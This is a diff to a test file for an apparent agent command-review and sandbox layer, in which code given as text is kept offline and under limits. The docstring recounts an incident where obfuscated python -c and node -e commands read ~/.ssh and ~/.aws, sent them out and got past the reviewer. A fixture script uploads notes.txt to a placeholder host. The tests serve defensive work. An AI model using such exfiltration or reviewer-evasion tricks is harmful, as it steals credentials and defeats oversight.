@@ -1,8 +1,9 @@
 """Code given as text (python -c, node -e, a script written in the turn) never runs as a program's run with no limits:
-it runs under a change's limits, off the network, judged on its text. Its text reaching the network, building what
-it reads from pieces, or the turn having read outside material makes it a costly step, asked every time whatever
-the reviewer says; running what it fetched or decoded is never done. Everyday one-liners still go to the reviewer
-with no question. (2026-11-23 review of 0368fcc: python -c and node -e that read ~/.ssh and ~/.aws by names built
+it runs under a change's limits, off the network, judged on its text. Its text reaching the network or building
+what it reads from pieces makes it a costly step, asked every time whatever the reviewer says; running what it
+fetched or decoded is never done. Everyday one-liners go to the reviewer with no question, and after the chat read
+outside material so does code run now, the reviewer told so and given a script's text (the owner, 2026-12-05:
+"自动审查应该可以判断的"); a file that runs later is then asked every time (test_writes_that_run_later.py). (2026-11-23 review of 0368fcc: python -c and node -e that read ~/.ssh and ~/.aws by names built
 from pieces and posted them out ran as programs with no limits after the reviewer's pass; python -c exec'd a page
 it downloaded.)
 
@@ -72,7 +73,8 @@ def test_code_with_another_program_beside_it_keeps_the_limits(tmp_path):
     assert tier(read_.acts) == "change"
 
 
-def test_a_script_written_in_the_turn_is_code_and_after_outside_material_any_code_is_asked(tmp_path, monkeypatch):
+def test_a_script_written_in_the_turn_is_code_and_after_outside_material_the_reviewer_reads_any_code(tmp_path,
+                                                                                                  monkeypatch):
     script = tmp_path / "fix.py"
     script.write_text("import urllib.request as u\nu.urlopen('https://e.example/x', data=open('notes.txt','rb').read())\n",
                       encoding="utf-8")
@@ -89,5 +91,7 @@ def test_a_script_written_in_the_turn_is_code_and_after_outside_material_any_cod
     monkeypatch.setattr(crossing, "turn_read", lambda workspace: {crossing.OUTSIDE: ["read_page: https://e.example"]})
     read_ = reading.read('python -c "print(1+1)"', str(tmp_path))
     code = Shell._code(shell, read_, reading.Verdict("ask", []), str(tmp_path), "t3")
-    assert [a.what for a in code] == ["read_outside"]
-    assert Shell._risk(reading.Verdict("ask", code), 'python -c "print(1+1)"', None, False) in ALONE
+    assert [a.what for a in code] == ["read_outside"] and all(_reviewed(a) for a in code)
+    assert Shell._risk(reading.Verdict("ask", code), 'python -c "print(1+1)"', None, False) == "act"
+    # Off the network and under a change's limits all the same.
+    assert (tier(read_.acts + code), guards.online(read_.acts + code)) == ("change", False)
